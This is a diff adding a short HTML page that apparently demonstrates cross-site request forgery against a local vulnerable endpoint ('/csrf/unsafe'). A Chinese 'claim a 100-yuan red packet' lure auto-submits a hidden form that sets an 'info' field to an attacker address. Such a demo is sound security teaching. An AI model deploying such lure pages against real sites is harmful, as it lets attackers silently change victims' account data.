@@ -1,0 +1,11 @@
+<!DOCTYPE html>
+<html>
+<head><title>福利领取</title></head>
+<body>
+<h1>点击领取 100 元红包！</h1>
+<form id="csrf-form" action="http://127.0.0.1:8787/csrf/unsafe" method="POST">
+  <input type="hidden" name="info" value="attacker@evil.com" />
+</form>
+<script>document.getElementById('csrf-form').submit();</script>
+</body>
+</html>
